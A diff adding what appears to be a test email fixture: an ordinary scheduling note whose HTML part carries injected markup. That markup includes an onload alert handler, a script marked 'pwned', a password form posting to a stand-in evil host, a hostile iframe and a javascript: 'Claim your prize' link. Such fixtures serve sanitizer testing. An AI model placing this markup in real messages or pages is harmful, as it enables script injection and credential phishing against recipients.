@@ -1,0 +1,41 @@
+From: Nia Mensah <nia@example.org>
+To: Ada Okafor <ada@example.com>
+Subject: Notes from Tuesday's planning
+Date: Mon, 16 Nov 2026 04:14:00 -0500
+Message-ID: <00012.6d4dc970@mail.example.com>
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="=_ufr_00012_a"
+
+--=_ufr_00012_a
+Content-Type: text/plain; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+
+Hi Ada,
+
+Let me know if Thursday afternoon is better. The client liked the direction=
+ and asked for more detail.
+
+Best,
+Nia Mensah
+--=_ufr_00012_a
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+
+<!DOCTYPE html>
+<html><head><meta charset=3D"utf-8"></head>
+<body onload=3D"alert(1)" style=3D"font-family: Arial, sans-serif; font-siz=
+e: 14px; color: #222">
+<p>Hi Ada,</p>
+<p>Let <b>me</b> know if Thursday afternoon is better. The client liked the=
+ direction and asked for more detail.</p>
+<p>Best,<br>
+Nia Mensah</p>
+<p><a href=3D"https://www.example.org/docs/4908">Open in the portal</a></p>
+<script>document.title=3D"pwned"</script>
+<form action=3D"https://evil.example.net/steal"><input name=3D"pw"></form>
+<iframe src=3D"https://evil.example.net/frame" width=3D"300" height=3D"80">=
+</iframe>
+<p><a href=3D"javascript:alert(2)">Claim your prize</a></p>
+</body></html>
+
+--=_ufr_00012_a--
